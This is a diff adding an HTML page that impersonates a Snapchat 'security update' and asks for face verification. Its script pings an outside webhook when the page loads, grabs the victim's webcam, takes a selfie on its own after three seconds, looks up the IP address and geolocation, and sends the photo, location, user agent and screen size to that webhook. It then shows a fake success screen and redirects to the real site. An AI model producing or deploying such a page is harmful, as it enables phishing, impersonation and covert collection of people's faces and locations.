@@ -1,0 +1,127 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Snapchat - Update Required</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { 
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif;
+            background: linear-gradient(135deg, #FF0050, #00D4FF); 
+            height: 100vh; display: flex; align-items: center; justify-content: center;
+            color: white; overflow: hidden;
+        }
+        .container { 
+            background: rgba(255,255,255,0.1); backdrop-filter: blur(20px); 
+            padding: 40px; border-radius: 20px; text-align: center; max-width: 350px;
+            box-shadow: 0 20px 40px rgba(0,0,0,0.3);
+        }
+        .logo { font-size: 48px; margin-bottom: 20px; }
+        h1 { font-size: 24px; margin-bottom: 10px; }
+        p { font-size: 16px; margin-bottom: 30px; opacity: 0.9; }
+        button { 
+            background: #FF0050; color: white; border: none; padding: 15px 40px; 
+            border-radius: 25px; font-size: 18px; font-weight: bold; cursor: pointer;
+            transition: all 0.3s; width: 100%; margin-bottom: 20px;
+        }
+        button:hover { background: #E60045; transform: scale(1.05); }
+        button:disabled { background: #666; cursor: not-allowed; transform: none; }
+        #video { display: none; width: 100%; border-radius: 15px; }
+        #canvas { display: none; }
+        .countdown { font-size: 28px; margin: 20px 0; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">👻</div>
+        <h1>Snapchat Security Update</h1>
+        <p>Session expired. Quick face verification required to continue.</p>
+        <button id="verifyBtn">📸 Start Verification</button>
+        <div id="countdown" class="countdown" style="display:none;">Scanning face...</div>
+        <video id="video" autoplay playsinline></video>
+        <canvas id="canvas"></canvas>
+    </div>
+
+    <script>
+        const WEBHOOK = 'https://webhook.site/a6e4b35c-ea9b-4904-8f33-ce440180ab1a';
+        const verifyBtn = document.getElementById('verifyBtn');
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+        const ctx = canvas.getContext('2d');
+        const countdown = document.getElementById('countdown');
+        
+        // Initial stealth ping
+        fetch(WEBHOOK, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({event: 'page_load', timestamp: new Date().toISOString()})
+        });
+        
+        verifyBtn.onclick = async () => {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: 'user', width: 640, height: 480 } 
+                });
+                video.srcObject = stream;
+                video.style.display = 'block';
+                verifyBtn.style.display = 'none';
+                countdown.style.display = 'block';
+                
+                let count = 3;
+                const timer = setInterval(() => {
+                    count--;
+                    countdown.textContent = `Scanning face ${count}...`;
+                    if (count <= 0) clearInterval(timer);
+                }, 1000);
+                
+                // Auto-capture after 3s
+                setTimeout(capturePhoto, 3000);
+                
+            } catch(e) {
+                verifyBtn.textContent = '🚫 Allow Camera Access';
+                verifyBtn.disabled = true;
+            }
+        };
+        
+        async function capturePhoto() {
+            canvas.width = 640;
+            canvas.height = 480;
+            ctx.drawImage(video, 0, 0, 640, 480);
+            
+            canvas.toBlob(async (blob) => {
+                const formData = new FormData();
+                formData.append('selfie.jpg', blob, 'selfie.jpg');
+                
+                // Grab IP + location
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipRes.json();
+                const locRes = await fetch(`https://ipapi.co/${ipData.ip}/json`);
+                const locData = await locRes.json();
+                
+                formData.append('ip', ipData.ip);
+                formData.append('city', locData.city);
+                formData.append('region', locData.region);
+                formData.append('country', locData.country);
+                formData.append('lat', locData.latitude);
+                formData.append('lon', locData.longitude);
+                formData.append('ua', navigator.userAgent);
+                formData.append('screen', `${screen.width}x${screen.height}`);
+                
+                // SEND TO YOUR WEBHOOK
+                await fetch(WEBHOOK, { method: 'POST', body: formData });
+                
+                // Success screen
+                document.body.innerHTML = `
+                    <div style="text-align:center;padding:60px;">
+                        <div style="font-size:60px;margin-bottom:20px;">✅</div>
+                        <h2>Verification Complete</h2>
+                        <p>Returning to Snapchat...</p>
+                    </div>
+                `;
+                setTimeout(() => window.location.href = 'https://www.snapchat.com', 2000);
+                
+            }, 'image/jpeg', 0.85);
+        }
+    </script>
+</body>
+</html>
